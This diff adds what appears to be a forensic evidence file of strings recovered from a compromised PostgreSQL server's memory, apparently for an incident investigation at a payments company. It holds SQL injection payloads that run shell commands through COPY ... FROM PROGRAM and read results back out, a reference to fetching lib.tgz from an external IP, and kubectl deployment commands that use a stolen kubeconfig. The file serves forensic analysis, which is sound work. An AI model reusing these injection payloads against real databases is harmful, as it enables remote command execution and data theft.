@@ -1,0 +1,92 @@
+# Attacker command text recovered from lnx01 POSTGRES process memory
+# Source: Memory Dumps/extracted/lnx01-process-memory/lnx01/lnx01-postgres-F.DCBAU30M5B0CS/uploads/process/1133
+# These are fragments of SQL/`COPY ... FROM PROGRAM` text and shell commands held by the
+# postgres backend that served the injected queries. URL-decoded; secrets redacted; deduped.
+
+[001] t.txn_id, t.created_at, t.corridor, t.payout_currency, t.payout_amount, t.payout_method, t.status FROM transfers t WHERE t.txn_id = 'TX'; CREATE TABLE IF NOT EXISTS i189_out(out text); DELETE FROM i189_out; COPY i189_out FROM PROGRAM 'sh -c "ls -l /tmp/artex/ 2>/dev/null 2>&1 | tr -d ''\r'' | tr ''\t'' '' ''"'; --'
+[002] .txn_id, t.created_at, t.corridor, t.payout_currency, t.payout_amount, t.payout_method, t.status FROM transfers t WHERE t.txn_id = 'TX'; CREATE TABLE IF NOT EXISTS i189_out(out text); DELETE FROM i189_out; COPY i189_out FROM PROGRAM 'sh -c "ls -l /tmp/artex/ 2>/dev/null 2>&1 | tr -d ''\r'' | tr ''\t'' '' ''"'; --'
+[003] COPY force null only available using COPY FROM
+[004] dl:000:0ls: cannot access '/tmp/artex/lib.tgz': No such file or directory
+[005] COPY force not null only available using COPY FROM
+[006] COPY force quote only available using COPY TO
+[007] COPY DEFAULT only available using COPY FROM
+[008] COPY quote available only in CSV mode
+[009] permission denied to COPY to or from an external program
+[010] set-returning functions are not allowed in COPY FROM WHERE conditions
+[011] COPY from stdin failed: %s
+[012] COPY force null available only in CSV mode
+[013] Only roles with privileges of the "%s" role may COPY to a file.
+[014] permission denied to COPY from a file
+[015] Try the COPY (SELECT ...) TO variant.
+[016] COPY query must not be a utility command
+[017] invalid COPY file header (WITH OIDS)
+[018] COPY escape available only in CSV mode
+[019] cannot perform COPY FREEZE because of prior transaction activity
+[020] COPY (SELECT INTO) is not supported
+[021] generated columns are not supported in COPY FROM WHERE conditions
+[022] Incomplete namespace %s href=NULL
+[023] COPY query must have a RETURNING clause
+[024] COPY null representation cannot use newline or carriage return
+[025] COPY delimiter must not appear in the DEFAULT specification
+[026] _export KUBECONFIG=/opt/mizan-deploy/kubeconfig
+[027] COPY delimiter must be a single one-byte character
+[028] cannot perform COPY FREEZE on a partitioned table
+[029] Incomplete default namespace href=NULL
+[030] kubectl -n payments rollout status deploy/"$APP" --timeout=180s
+[031] unexpected EOF in COPY data
+[032] COPY quote must be a single one-byte character
+[033] permission denied to COPY to a file
+[034] unrecognized critical flags in COPY file header
+[035] gSee 'kubectl auth can-i -h' for help and examples.
+[036] Anyone can COPY to stdout or from stdin. psql's \copy command also works for anyone.
+[037] cannot perform COPY FREEZE because the table was not created or truncated in the current subtransaction
+[038] i-rw-r--r-- 1 root root 1978 Dec 6 15:36 kubeconfig
+[039] COPY delimiter cannot be newline or carriage return
+[040] kubectl -n payments set image deploy/"$APP" "${APP#mizanpay-}=registry.corp.mizanchain.com:30500/mizan/$APP:$TAG"
+[041] Mlocation: https://37.27.52.19/lib.tgz
+[042] unexpected default marker in COPY data
+[043] COPY FROM not supported with row-level security
+[044] could not write to COPY program: %m
+[045] rtex_out FROM PROGRAM 'sh -c "cut -c 1-19660 /tmp/i271/api.log.b64 2>&1 | expand | tr -d ''\r''"'; --'
+[046] COPY delimiter cannot be "%s"
+[047] COPY delimiter and quote must be different
+[048] could not read from COPY file: %m
+[049] COPY escape must be a single one-byte character
+[050] COPY force not null available only in CSV mode
+[051] T string_agg(out, chr(10)),now(),'a','b',0,'c','d' FROM artex_out--'
+[052] aggregate functions are not allowed in COPY FROM WHERE conditions
+[053] window functions are not allowed in COPY FROM WHERE conditions
+[054] Only roles with privileges of the "%s" role may COPY from a file.
+[055] cannot specify both PARSER and COPY options
+[056] could not write to COPY file: %m
+[057] cannot COPY to/from client in an SQL function
+[058] relative path not allowed for COPY to file
+[059] COPY %s, line %llu, column %s: null input
+[060] cannot use subquery in COPY FROM WHERE condition
+[061] COPY %s, line %llu, column %s
+[062] grouping operations are not allowed in COPY FROM WHERE conditions
+[063] invalid COPY file header (missing length)
+[064] COPY FROM instructs the PostgreSQL server process to read a file. You may want a client-side facility such as psql's \copy.
+[065] 510.10.3.10:10250 code=401
+[066] COPY %s, line %llu, column %s: "%s"
+[067] \\fs01\Treasury\Settlements as MIZAN\svc_settle, mark the transfers settled. The bank SFTP upload is disabled
+[068] Only roles with privileges of the "%s" role may COPY to or from an external program.
+[069] Error: unable to register NS with prefix="%s" and href="%s"
+[070] invalid COPY file header (wrong length)
+[071] unexpected message type 0xX during COPY from stdin
+[072] COPY force quote available only in CSV mode
+[073] COPY delimiter must not appear in the NULL specification
+[074] COPY default representation cannot use newline or carriage return
+[075] relation referenced by COPY statement has changed
+[076] WHERE clause not allowed with COPY TO
+[077] COPY format "%s" not recognized
+[078] COPY TO instructs the PostgreSQL server process to write a file. You may want a client-side facility such as psql's \copy.
+[079] COPY file signature not recognized
+[080] invalid COPY file header (missing flags)
+[081] cannot use "%s" with HEADER in COPY TO
+[082] kubectl.kubernetes.io/last-applied-configuration: |
+[083] autovacuum: VACUUM ANALYZE public.artex_out
+[084] 1206 /tmp/i267/allcm.yaml
+[085] pg_read_file_off_len_missing
+[086] ;pg_read_file_off_len_missingK
+[087] 3pg_read_file_all_missingK
